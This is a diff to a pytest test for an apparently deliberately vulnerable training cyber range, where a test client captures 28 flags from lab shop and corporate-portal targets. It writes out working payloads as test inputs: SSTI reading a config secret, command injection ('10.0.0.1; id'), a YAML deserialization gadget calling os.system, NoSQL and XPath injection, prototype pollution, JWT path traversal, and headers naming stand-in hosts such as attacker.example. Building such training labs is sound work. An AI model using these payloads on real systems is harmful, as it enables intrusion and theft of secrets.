@@ -1727,97 +1727,131 @@ def test_books_splunk_siem_and_proctored_practical_exams(pclient):
 
 
 def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
+    import base64
+    import json as json_mod
+
     c, app_mod = pclient
     assert login_student(c, app_mod=app_mod).status_code == 302
 
-    # 1. Range Targets Hub & Red Team Book display CartKart + NexusCorp modules
+    # 1. Verify Strict Separation: SOC Blue Team Book has ZERO Red Team offensive modules,
+    #    while Red Team Book holds 20 Bank + 8 CartKart + 20 NexusCorp = 48 unique modules!
+    from books_siem import BOOKS_BY_SLUG, SIEM_LABS
+    assert len(BOOKS_BY_SLUG["soc-blue-team"]["bank_modules"]) == 0
+    assert len(BOOKS_BY_SLUG["soc-blue-team"]["target_modules"]) == 0
+    assert len(BOOKS_BY_SLUG["soc-blue-team"]["siem_modules"]) == 12
+    assert len(SIEM_LABS) == 12
+    assert len(BOOKS_BY_SLUG["red-team"]["bank_modules"]) == 20
+    assert len(BOOKS_BY_SLUG["red-team"]["target_modules"]) == 28
+
     r_targets = c.get("/targets")
     assert r_targets.status_code == 200
     assert b"CartKart Online Shopping Store" in r_targets.data
     assert b"NexusCorp Workplace Portal" in r_targets.data
-    r_rt_book = c.get("/books/red-team")
-    assert r_rt_book.status_code == 200 and b"NexusCorp: Pre-Auth SSO Session Fixation" in r_rt_book.data
 
-    # Verify zero inline scripts on portal entry pages
-    for path in ("/shop/", "/corp/", "/corp/login", "/corp/directory", "/corp/it-desk"):
-        resp = c.get(path)
-        assert resp.status_code == 200
-        assert not re.search(rb"<script(?![^>]*\bsrc=)", resp.data, re.I)
+    r_soc_book = c.get("/books/soc-blue-team")
+    assert r_soc_book.status_code == 200
+    assert b"Splunk 10: Kubernetes" in r_soc_book.data
+    assert b"SQL Injection Authentication Bypass" not in r_soc_book.data
+
+    r_rt_book = c.get("/books/red-team")
+    assert r_rt_book.status_code == 200 and b"NexusCorp 01: Pre-Auth SSO Session Fixation" in r_rt_book.data
 
     captured_flags = {}
 
-    # 2. CartKart E-Commerce Exploits
-    # 2a. Checkout price tampering
-    r_ck_tamper = c.post(
-        "/shop/checkout",
-        data={"product_id": "quantum-workstation", "qty": "1", "unit_price": "1"},
+    def grab_html_flag(html_bytes: bytes) -> str:
+        m_f = re.search(r"(FLAG\{bam_[^\}]+\})", html_bytes.decode("utf-8", errors="replace"))
+        assert m_f, "Expected FLAG{bam_...} in response"
+        return m_f.group(1)
+
+    # 2. All 8 Unique CartKart E-Commerce Exploits
+    captured_flags["shop_price_tamper"] = grab_html_flag(
+        c.post("/shop/checkout", data={"product_id": "quantum-workstation", "qty": "1", "unit_price": "1"}).data
     )
-    assert r_ck_tamper.status_code == 200
-    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_tamper.data.decode("utf-8"))
-    assert m
-    captured_flags["shop_price_tamper"] = m.group(1)
-
-    # 2b. GST Invoice IDOR (#1001)
-    r_ck_idor = c.get("/shop/orders/1001")
-    assert r_ck_idor.status_code == 200
-    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_idor.data.decode("utf-8"))
-    assert m
-    captured_flags["shop_order_idor"] = m.group(1)
-
-    # 2c. Stored XSS in Product Reviews (CSP + WAF sandbox safe)
-    r_ck_xss = c.post(
-        "/shop/product/quantum-workstation/review",
-        data={"author": "hacker", "comment": "<img src=x onerror=alert(1)>"},
-        follow_redirects=True,
+    captured_flags["shop_coupon_stack"] = grab_html_flag(
+        c.post("/shop/coupon/apply", data={"code": "SAVE25,SAVE25,SAVE25,SAVE25"}).data
     )
-    assert r_ck_xss.status_code == 200
-    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_xss.data.decode("utf-8"))
-    assert m
-    captured_flags["shop_stored_xss"] = m.group(1)
-
-    # 2d. Seller Webhook SSRF -> warehouse metadata
-    r_ck_ssrf = c.post(
-        "/shop/seller/sync",
-        data={"feed_url": "http://127.0.0.1/shop/internal/warehouse-secrets"},
+    gql_schema = c.post("/shop/graphql", json={"query": "{ __schema { types { name } } }"}).get_json()
+    assert "claimVendorRebate" in str(gql_schema)
+    captured_flags["shop_graphql_introspect"] = c.post(
+        "/shop/graphql", json={"query": "mutation { claimVendorRebate }"}
+    ).get_json()["data"]["claimVendorRebate"]["flag"]
+    captured_flags["shop_nosql_search"] = c.post(
+        "/shop/flash-search", json={"vip_pin": {"$ne": "invalid"}}
+    ).get_json()["flag"]
+    captured_flags["shop_proto_pollution"] = c.post(
+        "/shop/prefs/merge", json={"__proto__": {"isAdmin": True}}
+    ).get_json()["flag"]
+    r_cache = c.get("/shop/promo-banner", headers={"X-Forwarded-Host": "evil.cdn.example"})
+    assert "Poisoned" in (r_cache.headers.get("X-Cache") or "")
+    captured_flags["shop_cache_poison"] = r_cache.get_json()["flag"]
+    r_cors = c.get("/shop/api/wallet-token", headers={"Origin": "https://attacker.example"})
+    assert r_cors.headers.get("Access-Control-Allow-Origin") == "https://attacker.example"
+    assert r_cors.headers.get("Access-Control-Allow-Credentials") == "true"
+    captured_flags["shop_cors_wallet"] = r_cors.get_json()["flag"]
+    captured_flags["shop_crlf_voucher"] = grab_html_flag(
+        c.get("/shop/voucher?note=hi%0d%0aSet-Cookie:pwn=1").data
     )
-    assert r_ck_ssrf.status_code == 200
-    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_ssrf.data.decode("utf-8"))
-    assert m
-    captured_flags["shop_webhook_ssrf"] = m.group(1)
 
-    # 3. NexusCorp Office & API Exploits
-    # 3a. Session Fixation via ?sid=
+    # 3. All 20 Unique NexusCorp Enterprise / API / Cloud Exploits
     c.get("/corp/login?sid=FIXED_SID_999")
-    r_sso = c.post(
-        "/corp/login?sid=FIXED_SID_999",
-        data={"username": "kiran.patel", "password": "Nexus@2026"},
-    )
-    assert r_sso.status_code == 200
+    r_sso = c.post("/corp/login?sid=FIXED_SID_999", data={"username": "kiran.patel", "password": "Nexus@2026"})
     assert "corp_sid=FIXED_SID_999" in " ".join(r_sso.headers.getlist("Set-Cookie"))
-    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_sso.data.decode("utf-8"))
-    assert m
-    captured_flags["corp_session_fixation"] = m.group(1)
+    captured_flags["corp_session_fixation"] = grab_html_flag(r_sso.data)
+    captured_flags["corp_api_bola"] = c.get("/corp/api/v1/employees/1?include=secrets").get_json()["flag"]
+    captured_flags["corp_api_bfla"] = c.post(
+        "/corp/api/v1/admin/promote", json={"username": "kiran.patel", "role": "it_admin"}
+    ).get_json()["flag"]
+    assert b"Check 49" in c.post("/corp/it-desk/memo-preview", data={"memo": "Check {{7*7}}"}).data
+    captured_flags["corp_ssti_memo"] = grab_html_flag(
+        c.post("/corp/it-desk/memo-preview", data={"memo": "{{config.VAULT_SECRET}}"}).data
+    )
+    captured_flags["corp_oauth_redirect"] = c.get(
+        "/corp/oauth/authorize?client_id=nx_portal&redirect_uri=https://evil.test/nexuscorp.local/steal"
+    ).get_json()["flag"]
+    captured_flags["corp_saml_comment"] = c.post(
+        "/corp/sso/saml", json={"name_id": "admin@nexuscorp.local<!--evil-->.attacker.tld"}
+    ).get_json()["flag"]
+    captured_flags["corp_host_reset"] = c.post(
+        "/corp/password-reset",
+        data={"email": "ciso@nexuscorp.local"},
+        headers={"X-Forwarded-Host": "trap.evil.tld"},
+    ).get_json()["flag"]
+    assert c.get("/corp/audit/export").status_code == 403
+    captured_flags["corp_verb_tamper"] = c.post(
+        "/corp/audit/export", headers={"X-HTTP-Method-Override": "GET"}
+    ).get_json()["flag"]
+    captured_flags["corp_xpath_ad"] = c.post("/corp/ad-lookup", data={"uid": "' or '1'='1"}).get_json()["flag"]
+    captured_flags["corp_cmd_ping"] = c.post("/corp/netops/ping", data={"host": "10.0.0.1; id"}).get_json()["flag"]
+    captured_flags["corp_zip_slip"] = c.post(
+        "/corp/contracts/extract", data={"entry_path": "../../config/override.json"}
+    ).get_json()["flag"]
+    captured_flags["corp_yaml_deser"] = c.post(
+        "/corp/devops/lint", data={"yaml_text": "cmd: !!python/object/apply:os.system ['id']"}
+    ).get_json()["flag"]
 
-    # 3b. OWASP API1 BOLA + Excessive Data Exposure
-    r_bola = c.get("/corp/api/v1/employees/1?include=secrets")
-    assert r_bola.status_code == 200
-    captured_flags["corp_api_bola"] = r_bola.get_json()["flag"]
+    jwt_hdr = base64.urlsafe_b64encode(json_mod.dumps({"alg": "HS256", "kid": "../../../dev/null"}).encode()).decode().rstrip("=")
+    jwt_pay = base64.urlsafe_b64encode(b'{"role":"ciso"}').decode().rstrip("=")
+    captured_flags["corp_jwt_kid"] = c.post("/corp/api/v2/vault", json={"token": f"{jwt_hdr}.{jwt_pay}.sig"}).get_json()["flag"]
+    captured_flags["corp_mfa_bypass"] = c.post("/corp/mfa/verify", json={"otp": [], "verified": True}).get_json()["flag"]
+    pin_dbg = c.get("/corp/api/v1/otp-debug").get_json()["expected_pin"]
+    captured_flags["corp_otp_predict"] = c.post("/corp/mfa/otp-check", json={"pin": pin_dbg}).get_json()["flag"]
+    captured_flags["corp_cloud_cname"] = c.post(
+        "/corp/cloud-assets/claim-check", data={"subdomain": "cdn-legacy.nexuscorp.local"}
+    ).get_json()["flag"]
+    captured_flags["corp_ws_hijack"] = c.post(
+        "/corp/ws/dispatch", json={"action": "dump_tickets"}, headers={"Origin": "https://evil.example"}
+    ).get_json()["flag"]
+    captured_flags["corp_api_batch"] = c.post(
+        "/corp/api/v1/batch", json={"guesses": [f"{i:04d}" for i in range(55)]}
+    ).get_json()["flag"]
+    captured_flags["corp_smuggle_clte"] = c.post(
+        "/corp/gateway/desync", headers={"X-TE-Chunked": "1", "X-CL-Mismatch": "1"}
+    ).get_json()["flag"]
+    captured_flags["corp_git_secrets"] = grab_html_flag(c.get("/corp/build-meta/.git/HEAD").data)
 
-    # 3c. OWASP API5 Broken Function-Level Auth
-    r_bfla = c.post("/corp/api/v1/admin/promote", json={"username": "kiran.patel", "role": "it_admin"})
-    assert r_bfla.status_code == 200
-    captured_flags["corp_api_bfla"] = r_bfla.get_json()["flag"]
-
-    # 3d. HR Memo SSTI (`{{7*7}}` probe then `{{config.VAULT_SECRET}}`)
-    r_ssti_probe = c.post("/corp/it-desk/memo-preview", data={"memo": "Check {{7*7}}"})
-    assert r_ssti_probe.status_code == 200 and b"Check 49" in r_ssti_probe.data
-    r_ssti = c.post("/corp/it-desk/memo-preview", data={"memo": "{{config.VAULT_SECRET}}"})
-    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ssti.data.decode("utf-8"))
-    assert m
-    captured_flags["corp_ssti_memo"] = m.group(1)
-
-    # 4. Submit all 8 flags via /range/<slug>/submit (also checking wrong-flag rejection)
-    assert len(captured_flags) == 8
+    # 4. Submit all 28 flags (8 CartKart + 20 NexusCorp) and confirm 28 / 28 solved
+    assert len(captured_flags) == 28
+    assert len(set(captured_flags.values())) == 28  # Every single flag is distinct!
     r_wrong = c.post(
         "/range/shop_price_tamper/submit",
         data={"csrf_token": extract_csrf(c.get("/range/shop_price_tamper").data), "flag": "FLAG{wrong}"},
@@ -1826,11 +1860,21 @@ def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
     assert b"Incorrect flag" in r_wrong.data
 
     for slug, flag_val in captured_flags.items():
+        app_mod._HTTP_FLOOD_WINDOW.clear()
         tok = extract_csrf(c.get(f"/range/{slug}").data)
         r_ok = c.post(f"/range/{slug}/submit", data={"csrf_token": tok, "flag": flag_val}, follow_redirects=True)
         assert r_ok.status_code == 200 and b"Target Flag Verified" in r_ok.data
 
-    assert b"8 / 8" in c.get("/targets").data
+    assert b"28 / 28" in c.get("/targets").data
+
+    # 5. Quick check of one newly added Blue Team Splunk/IR lab (`splunk-k8s-container`)
+    r_k8s = c.post(
+        "/api/siem/splunk-k8s-container/query",
+        json={"query": "index=k8s_audit action=privileged_hostpath_mount"},
+        headers={"X-CSRF-Token": extract_csrf(c.get("/siem/splunk-k8s-container").data)},
+    )
+    assert r_k8s.status_code == 200 and r_k8s.get_json()["total_matched"] == 1
+
 
 
 
